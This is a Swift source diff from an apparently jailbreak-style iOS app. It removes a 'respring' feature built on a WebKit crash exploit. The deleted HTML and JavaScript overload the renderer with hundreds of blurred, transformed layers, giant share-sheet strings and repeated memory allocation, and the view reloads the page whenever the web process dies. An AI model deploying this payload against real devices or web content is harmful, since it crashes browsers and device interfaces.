@@ -6,7 +6,6 @@
 import Foundation
 import SwiftUI
 import UIKit
-import WebKit
 
 enum SamaePaths {
     nonisolated static var fm: FileManager { .default }
@@ -203,77 +202,3 @@ enum SamaeDevice {
     }
 }
 
-// MARK: - Jailed WebKit Respring (Adapted from GPLv3 Erosion by @neonmodder123 & @skadz108)
-
-private let samaeRespringHTML = """
-<!DOCTYPE html>
-<html>
-    <body>
-        <iframe id="frame" srcdoc="" sandbox="allow-forms allow-modals allow-orientation-lock allow-pointer-lock allow-popups allow-presentation allow-scripts"></iframe>
-        <script>
-            const frame = document.getElementById('frame');
-            const respringScript = `
-                <html>
-                <body>
-                    <script>
-                        const container = document.createElement('div');
-                        container.style.cssText = 'perspective: 1px; perspective-origin: 9999999% 9999999%;';
-                        document.body.appendChild(container);
-                        for (let i = 0; i < 500; i++) {
-                            let d = document.createElement('div');
-                            d.style.cssText = 'position: absolute; width: 100vw; height: 100vh; backdrop-filter: blur(100px); -webkit-backdrop-filter: blur(100px); transform: translate3d(100000px, 100000px, ' + i + 'px) rotateY(90deg);';
-                            container.appendChild(d);
-                        }
-                        setInterval(() => {
-                            navigator.share({ title: 'R', text: 'R'.repeat(100000) }).catch(() => {});
-                            let x = new Uint8Array(1024 * 1024 * 10);
-                            crypto.getRandomValues(x);
-                        }, 0);
-                    <\\/script>
-                </body>
-                </html>
-            `;
-            frame.srcdoc = respringScript;
-        </script>
-    </body>
-</html>
-"""
-
-struct SamaeRespringView: UIViewRepresentable {
-    final class Coordinator: NSObject, WKNavigationDelegate {
-        var didInitialLoad = false
-        var retryCount = 0
-
-        func webViewWebContentProcessDidTerminate(_ webView: WKWebView) {
-            guard retryCount < 6 else { return }
-            retryCount += 1
-            webView.loadHTMLString(samaeRespringHTML, baseURL: nil)
-        }
-    }
-
-    func makeCoordinator() -> Coordinator { Coordinator() }
-
-    func makeUIView(context: Context) -> WKWebView {
-        let prefs = WKWebpagePreferences()
-        prefs.allowsContentJavaScript = true
-        let config = WKWebViewConfiguration()
-        config.defaultWebpagePreferences = prefs
-
-        let bounds = UIApplication.shared.connectedScenes
-            .compactMap { $0 as? UIWindowScene }
-            .first { $0.activationState == .foregroundActive || $0.activationState == .foregroundInactive }?
-            .effectiveGeometry.coordinateSpace.bounds ?? CGRect(x: 0, y: 0, width: 440, height: 956)
-
-        let webView = WKWebView(frame: bounds, configuration: config)
-        webView.backgroundColor = .black
-        webView.isOpaque = true
-        webView.navigationDelegate = context.coordinator
-        return webView
-    }
-
-    func updateUIView(_ webView: WKWebView, context: Context) {
-        guard !context.coordinator.didInitialLoad else { return }
-        context.coordinator.didInitialLoad = true
-        webView.loadHTMLString(samaeRespringHTML, baseURL: nil)
-    }
-}
